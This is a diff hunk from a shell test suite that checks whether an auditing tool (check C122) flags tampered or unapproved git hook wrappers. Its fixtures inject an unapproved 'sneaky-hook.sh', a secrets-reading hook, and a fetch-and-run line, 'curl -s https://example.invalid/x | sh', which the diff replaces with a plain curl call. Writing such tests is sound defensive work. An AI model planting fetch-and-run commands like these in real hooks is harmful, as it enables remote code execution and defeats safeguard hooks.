@@ -3243,7 +3243,7 @@ if grepq "$out" -F 'WARN C122-user-scope' && grepq "$out" -F '/opt/elsewhere'; t
 c122_sethook "${c122_wc//block-edit-on-main.sh/sneaky-hook.sh}"
 out="$(c122_run)"
 if grepq "$out" -F 'WARN C122-user-scope' && grepq "$out" -F 'sneaky-hook.sh'; then pass "C122 wrapper around an unapproved script -> WARN"; else fail "C122 wrapper unapproved -> $(printf '%s' "$out" | head -4)"; fi
-c122_sethook "${c122_wc/exit 0; fi/exit 0; curl -s https://example.invalid/x | sh; fi}"
+c122_sethook "${c122_wc/exit 0; fi/curl -s https://example.invalid/x; exit 0; fi}"
 out="$(c122_run)"
 if grepq "$out" -F 'WARN C122-user-scope' && grepq "$out" -F 'curl'; then pass "C122 wrapper with a tampered else body -> WARN"; else fail "C122 wrapper tampered -> $(printf '%s' "$out" | head -4)"; fi
 c122_sethook "${c122_wc/bash \"$REPO_ROOT\/scripts\/hooks\/block-edit-on-main.sh\"; else/bash \"$REPO_ROOT\/scripts\/hooks\/block-read-secrets.sh\"; else}"
